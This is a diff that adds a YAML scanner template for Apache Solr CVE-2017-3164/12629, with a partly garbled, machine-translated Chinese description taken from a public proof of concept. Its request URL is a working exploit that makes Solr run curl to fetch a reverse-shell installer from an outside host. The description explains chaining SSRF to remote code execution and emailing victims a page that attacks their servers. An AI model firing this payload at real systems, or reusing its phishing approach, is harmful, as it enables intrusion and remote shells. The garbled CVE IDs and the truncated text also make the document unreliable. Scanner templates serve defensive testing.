@@ -1,0 +1,105 @@
+Id:
+VulnIde: 'vuln-Tss-5715'
+Name: 'CVE-2017-3164|CVE-2017-1262-'
+CVEId: 'CVE-2017-3164'
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: '/solr/NAME_OF_COLECTION/select?q=xxx&shards=localhost:8983/solr/NAME_OF_COLECTION/config%23&stream.body={%22add-listener%22:{%22event%22:%22postCommit%22,%22name%22:%22newlistener%22,%22class%22:%22solr.RunExecutableListener%22,%22exe%22:%22curl%22,%22dir%22:%22/usr/bin/%22,%22args%22:[%22https://raw.githubusercontent.com/tdwyer/reverse_shells/master/installrevshell%22,%22-o%22,%22/tmp/installrevshell%22]}}&isShard=true'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】CVE-2017-3164|CVE-2017-1262-
+  
+  【复现要点（语料节选）】
+  %3Ch1%3EApache Solr Poc UTE-2017-3164 UTE-2017-12629%3C/h1%3E
+  %3Cp%3E此文件夹包含Apache Solr漏洞利用示例UTE-2017-3164 UTE-2017-12629%3C/p%3E
+  %3Cp%3E仅用于教育目的，并获得Apache Solr服务器所有者的完全许可。%3C/p%3E
+  %3Cp%3E您需要知道Apache Solr服务器的IP或DNS名称以及集合的名称。%3C/p%3E
+  %3Cp%3E#UTE-2017-3164%3C/p%3E
+  %3Cp%3E服务器端请求伪造服务器Solr，版本1.3至7.6（含）。由于“shards”参数没有相应的白名单机制，因此可以访问服务器的远程攻击者可以让Solr对任何可到达的URL执行HTTGET请求。%3C/p%3E
+  %3Chr%3E
+  %3Cp%3E这个SSRF非常强大，因为您所要做的就是向它发送一个GET请求，它就会向目标发出一个Post请求。此外，您还可以与GET请求一起提供Post请求主体作为URL参数。%3C/p%3E
+  %3Cp%3E#UTE-2017-12629%3C/p%3E
+  %3Cp%3ERmote代码执行在7.1之前的Apache Solr和7.1之前的Apache Lucene中进行，方法是利用XXE并使用Protect API添加监听器命令来到达RunExecutableDeliverable类。尽管Elasticsearch使用Lucene，但它并不容易受到这种影响。请注意，ML外部实体扩展漏洞发生在HTML查询解析器中，默认情况下，该解析器可用于任何参数defType=xmlparser的查询请求，并且可以利用该漏洞将恶意数据上传到/upload请求处理程序或使用https包装器将恶意数据作为Blind XXE，以便从Solr服务器读取任意本地文件。另请注意，第二个漏洞与使用所有受影响的Solr版本上均可用的RunExecutable Buttons远程执行代码有关。%3C/p%3E
+  %3Chr%3E
+  %3Cp%3E我只是选择了这个RCE来利用，但Apache Solr有很多RCE漏洞，您可以通过SSRF利用这些漏洞。您还可以轻松地利用Solr服务器可以访问的任何其他服务器，例如提供Redis命令并在Redis服务器上获取反向Shell。%3C/p%3E
+  %3Ch1%3Eexploit-javascript.html%3C/h1%3E
+  %3Cp%3E您可以在公共Web服务器上托管此文件，然后通过电子邮件将其发送给目标用户。如果目标加载网页，JavaScript将自动利用Apache Solr服务器。%3C/p%3E
+  %3Cp%3E需要在'？n=' URL参数。这样，您就可以向多个目标发送电子邮件，并为每个目标拥有唯一的
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-10014）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=110014
+  https://github.com/tdwyer/PoC_CVE-2017-3164_CVE-2017-1262
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: CVE-2017-3164|CVE-2017-1262-
+    Description: |
+      【语料描述】CVE-2017-3164|CVE-2017-1262-
+      
+      【复现要点（语料节选）】
+      %3Ch1%3EApache Solr Poc UTE-2017-3164 UTE-2017-12629%3C/h1%3E
+      %3Cp%3E此文件夹包含Apache Solr漏洞利用示例UTE-2017-3164 UTE-2017-12629%3C/p%3E
+      %3Cp%3E仅用于教育目的，并获得Apache Solr服务器所有者的完全许可。%3C/p%3E
+      %3Cp%3E您需要知道Apache Solr服务器的IP或DNS名称以及集合的名称。%3C/p%3E
+      %3Cp%3E#UTE-2017-3164%3C/p%3E
+      %3Cp%3E服务器端请求伪造服务器Solr，版本1.3至7.6（含）。由于“shards”参数没有相应的白名单机制，因此可以访问服务器的远程攻击者可以让Solr对任何可到达的URL执行HTTGET请求。%3C/p%3E
+      %3Chr%3E
+      %3Cp%3E这个SSRF非常强大，因为您所要做的就是向它发送一个GET请求，它就会向目标发出一个Post请求。此外，您还可以与GET请求一起提供Post请求主体作为URL参数。%3C/p%3E
+      %3Cp%3E#UTE-2017-12629%3C/p%3E
+      %3Cp%3ERmote代码执行在7.1之前的Apache Solr和7.1之前的Apache Lucene中进行，方法是利用XXE并使用Protect API添加监听器命令来到达RunExecutableDeliverable类。尽管Elasticsearch使用Lucene，但它并不容易受到这种影响。请注意，ML外部实体扩展漏洞发生在HTML查询解析器中，默认情况下，该解析器可用于任何参数defType=xmlparser的查询请求，并且可以利用该漏洞将恶意数据上传到/upload请求处理程序或使用https包装器将恶意数据作为Blind XXE，以便从Solr服务器读取任意本地文件。另请注意，第二个漏洞与使用所有受影响的Solr版本上均可用的RunExecutable Buttons远程执行代码有关。%3C/p%3E
+      %3Chr%3E
+      %3Cp%3E我只是选择了这个RCE来利用，但Apache Solr有很多RCE漏洞，您可以通过SSRF利用这些漏洞。您还可以轻松地利用Solr服务器可以访问的任何其他服务器，例如提供Redis命令并在Redis服务器上获取反向Shell。%3C/p%3E
+      %3Ch1%3Eexploit-javascript.html%3C/h1%3E
+      %3Cp%3E您可以在公共Web服务器上托管此文件，然后通过电子邮件将其发送给目标用户。如果目标加载网页，JavaScript将自动利用Apache Solr服务器。%3C/p%3E
+      %3Cp%3E需要在'？n=' URL参数。这样，您就可以向多个目标发送电子邮件，并为每个目标拥有唯一的
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-10014）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-10014)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-10014). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
